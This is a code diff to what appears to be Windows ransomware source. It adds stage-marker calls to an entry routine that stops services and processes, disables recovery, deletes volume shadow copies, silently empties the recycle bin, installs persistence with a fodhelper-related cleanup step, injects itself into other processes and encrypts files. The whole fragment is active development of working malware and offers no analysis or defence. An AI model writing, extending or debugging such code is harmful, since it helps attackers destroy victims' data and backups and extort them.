@@ -877,7 +877,7 @@ void entry() {
           ExitProcess(0);
       }
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
-      if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); ExitProcess(0); }
+      if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
       if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
     { int nn = 0; LPWSTR* nv = CommandLineToArgvW(GetCommandLineW(), &nn); BOOL ni = nv && argz_option(nn, nv, L"noinj"); if (!ni && !_is_injected() && _inject_self()) ExitProcess(0); }
@@ -906,8 +906,8 @@ void entry() {
 
         
         if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC");
-        _stop_processes();
-        _remove_shadows();
+        _stop_processes(); _mk("PROC");
+        _remove_shadows(); _mk("VSS");
 
         SHEmptyRecycleBinA(0, 0, SHERB_NOCONFIRMATION | SHERB_NOPROGRESSUI | SHERB_NOSOUND);
 
@@ -1049,7 +1049,7 @@ void entry() {
             _kill_recovery();
             _shell_back();
             _self_clean();
-_remove_shadows();
+_remove_shadows(); _mk("VSS");
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
                 CloseHandle(hP_Threads[i]);
                 CloseHandle(hF_Threads[i]);
